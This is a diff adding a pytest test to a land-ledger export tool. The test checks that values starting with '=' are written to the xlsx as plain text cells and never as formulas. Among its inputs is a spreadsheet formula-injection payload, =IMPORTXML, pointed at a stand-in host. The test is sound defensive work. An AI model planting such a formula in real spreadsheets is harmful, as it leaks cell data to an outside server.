@@ -198,6 +198,24 @@ def test_sheet_tu_cap_nhat_khi_so_doi_chi_dia_ban_da_co_sheet(may_khach, vao, db
     assert SDS.chay_mot_luot(app_thu) == {db.id: None}
 
 
+def test_sheet_chu_bang_dau_bang_la_o_chu(phien, db):
+    """BM-9: chữ '=…' của sổ (chủ, ghi chú, diện tích dạng chữ) và tên thôn do quản trị viên đặt vào xlsx tải lên Drive là Ô CHỮ (không
+    thẻ <f>) — Drive đổi xlsx thành Google Sheet giữ ô chữ là chữ, nên =IMPORTXML(…) không chạy trên Sheet người khác mở."""
+    import zipfile
+    r = phien.query(M.TheoDoiThua).filter_by(dia_ban_id=db.id, ma_to_thua='12_34').one()
+    r.gia_tri = {**r.gia_tri, 'Thông tin chủ': '=IMPORTXML("http://x.invalid/?q="&L2,"//a")', 'Ghi chú': '=1+1', 'Diện tích': '=2'}
+    phien.query(M.Thon).filter_by(dia_ban_id=db.id, ten='Thôn B').one().ten = '=Thôn B'
+    phien.commit()
+    nd = SDS.dung_xlsx(phien, db)
+    wb = openpyxl.load_workbook(io.BytesIO(nd))
+    o = {c.value: c.data_type for ws in wb.worksheets for hang in ws.iter_rows() for c in hang
+         if isinstance(c.value, str) and c.value.startswith('=')}
+    assert o == {'=IMPORTXML("http://x.invalid/?q="&L2,"//a")': 's', '=1+1': 's', '=2': 's', '=Thôn B': 's'}
+    with zipfile.ZipFile(io.BytesIO(nd)) as z:
+        assert not [n for n in z.namelist() if n.startswith('xl/worksheets/') and b'<f>' in z.read(n)]
+    assert '=Thôn B' in wb.sheetnames
+
+
 @pytest.mark.chi_python('Drive giả trong tiến trình (app.state.drive_kho)')
 def test_chia_se_theo_gmail_va_quyen(may_khach, vao, db, drive, app_thu):
     u = f'/api/v1/dia-ban/{db.id}/so-theo-doi'
